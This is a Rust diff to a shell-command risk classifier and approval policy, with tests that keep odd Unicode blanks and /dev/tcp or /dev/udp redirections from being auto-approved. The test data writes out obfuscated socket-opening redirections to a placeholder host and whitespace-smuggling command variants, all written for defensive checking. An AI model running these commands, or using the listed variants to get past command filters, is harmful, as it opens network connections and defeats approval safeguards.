@@ -325,11 +325,22 @@ pub fn authorize(
 }
 
 /// Keeps line breaks (each line is a separate command for `classify_risk`) and
-/// collapses runs of blanks inside a line.
+/// collapses runs of spaces and tabs inside a line.
+///
+/// Audit K10: only `\n` breaks a line and only spaces and tabs are collapsed,
+/// where bash splits words too. Any other blank (U+00A0, U+3000, VT, FF, a lone
+/// CR) is part of a word for bash, so it stays: what is classified and matched
+/// is the text the shell reads, and `classify_risk` and `Policy::evaluate` keep
+/// it from low and from rules.
 fn compact_lines(command: &str) -> String {
     command
-        .lines()
-        .map(|line| line.split_whitespace().collect::<Vec<_>>().join(" "))
+        .split('\n')
+        .map(|line| {
+            line.split([' ', '\t'])
+                .filter(|word| !word.is_empty())
+                .collect::<Vec<_>>()
+                .join(" ")
+        })
         .filter(|line| !line.is_empty())
         .collect::<Vec<_>>()
         .join("\n")
@@ -641,6 +652,130 @@ mod tests {
             assert_eq!(summary.risk, risk, "{full}");
             assert!(summary.command.contains("[REDACTED]"), "{full}");
             assert!(!summary.command.contains("run.sh"), "{full}");
+        }
+    }
+
+    /// The live order: the terminal-text summary, the transcript check, then the
+    /// rules on the summary it gives (`ApprovalRules::try_apply`).
+    fn verified_decision(
+        policy: &crate::approval::policy::Policy,
+        full: &str,
+    ) -> (ApprovalSummary, CommandAuthority, bool) {
+        let context = format!("Bash command\n\n  {full}\n  Synthetic description");
+        let pending = vec![full.to_owned()];
+        let (summary, authority) = authorize(
+            crate::approval::detect::native_summary(QUESTION, &context),
+            QUESTION,
+            &context,
+            Some(&pending),
+        );
+        let allowed = authority == CommandAuthority::Verified
+            && policy
+                .evaluate(&summary.command, "/synthetic", &summary.risk)
+                .allowed;
+        (summary, authority, allowed)
+    }
+
+    #[test]
+    fn audit_k10_a_blank_bash_does_not_split_at_is_never_low_or_matched() {
+        // bash splits words only at space, tab and line feed. With any other
+        // blank, `head<blank>sub/synthetic.sh` is one word: a program in the
+        // working folder. Read with the blank as a space it is `head` and a path.
+        let policy = crate::approval::policy::Policy::from_yaml(
+            b"version: 1\nrules:\n - id: head\n   command: '^head '\n - id: literal\n   command: '^head sub/synthetic\\.sh$'\n",
+        );
+        assert!(policy.warnings.is_empty(), "{:?}", policy.warnings);
+        let mut commands: Vec<String> = [
+            '\u{a0}', '\u{3000}', '\u{2003}', '\u{202f}', '\u{1680}', '\u{2028}', '\u{85}',
+            '\u{b}', '\u{c}',
+        ]
+        .iter()
+        .map(|blank| format!("head{blank}sub/synthetic.sh"))
+        .collect();
+        // At either end the blank is part of the first or the last word too.
+        commands.extend(
+            [
+                "\u{a0}head sub/synthetic.sh",
+                "head sub/synthetic.sh\u{3000}",
+                "head sub/synthetic.sh\u{b}",
+                "head sub/synthetic.sh\r",
+            ]
+            .map(String::from),
+        );
+        for full in &commands {
+            let (summary, authority, allowed) = verified_decision(&policy, full);
+            assert_eq!(authority, CommandAuthority::Verified, "{full:?}");
+            assert_eq!(&summary.command, full, "{full:?}: classified as written");
+            assert_ne!(summary.risk, "low", "{full:?}");
+            assert!(!allowed, "{full:?}");
+            // A caller that says low is not believed either.
+            assert!(
+                !policy.evaluate(full, "/synthetic", "low").allowed,
+                "{full:?}"
+            );
+        }
+        // Spaces and tabs are where bash splits too: still low and matched.
+        for full in [
+            "head sub/synthetic.sh",
+            "head\tsub/synthetic.sh",
+            "head  sub/synthetic.sh",
+        ] {
+            let (summary, authority, allowed) = verified_decision(&policy, full);
+            assert_eq!(authority, CommandAuthority::Verified, "{full:?}");
+            assert_eq!(summary.command, "head sub/synthetic.sh", "{full:?}");
+            assert_eq!(summary.risk, "low", "{full:?}");
+            assert!(allowed, "{full:?}");
+        }
+    }
+
+    #[test]
+    fn audit_k12_a_redirection_from_a_network_device_is_never_low_or_matched() {
+        // bash opens a TCP or UDP socket (with a name lookup) for a redirection
+        // from `/dev/tcp/HOST/PORT` or `/dev/udp/HOST/PORT`.
+        let policy = crate::approval::policy::Policy::from_yaml(
+            // `^cat ` alone would be disabled: it matches a representative block.
+            b"version: 1\nrules:\n - id: status\n   command: '^git status'\n - id: cat\n   command: '^cat (<|\\./)'\n",
+        );
+        assert!(policy.warnings.is_empty(), "{:?}", policy.warnings);
+        for full in [
+            "git status < /dev/tcp/synthetic.invalid/80",
+            "git status </dev/udp/synthetic.invalid/53",
+            "git status 0</dev/tcp/synthetic.invalid/80",
+            "cat ./a.txt < /dev/tcp/$synthetic.synthetic.invalid/53",
+            // Case, quotes and backslashes.
+            "git status < /DEV/TCP/synthetic.invalid/80",
+            "git status < /Dev/Udp/synthetic.invalid/53",
+            r#"git status < "/dev/tcp/synthetic.invalid/80""#,
+            "git status < '/dev/tcp'/synthetic.invalid/80",
+            r#"git status < /dev/"tcp"/synthetic.invalid/80"#,
+            r"git status < /dev/t\cp/synthetic.invalid/80",
+            "git status < /dev/tc''p/synthetic.invalid/80",
+            // An expansion or a glob in the file an input redirection opens.
+            "git status < /dev/$synthetic/synthetic.invalid/80",
+            "git status < $synthetic",
+            r#"git status <"$synthetic""#,
+            "cat < /dev/t?p/synthetic.invalid/80",
+            "cat < /dev/[t]cp/synthetic.invalid/80",
+        ] {
+            let (summary, authority, allowed) = verified_decision(&policy, full);
+            assert_eq!(authority, CommandAuthority::Verified, "{full}");
+            assert_ne!(summary.risk, "low", "{full}");
+            assert!(!allowed, "{full}");
+            let decision = policy.evaluate(full, "/synthetic", "low");
+            assert!(!decision.allowed, "{full}");
+            assert_eq!(decision.reason, "危険操作は自動承認できません", "{full}");
+        }
+        // Still low and matched: a redirection from a file, and output to
+        // PowerShell's null device.
+        for full in [
+            "git status < ./synthetic.txt",
+            "cat < ./synthetic.txt",
+            "cat ./synthetic.txt 2>\"$null\"",
+        ] {
+            let (summary, authority, allowed) = verified_decision(&policy, full);
+            assert_eq!(authority, CommandAuthority::Verified, "{full}");
+            assert_eq!(summary.risk, "low", "{full}");
+            assert!(allowed, "{full}");
         }
     }
 }
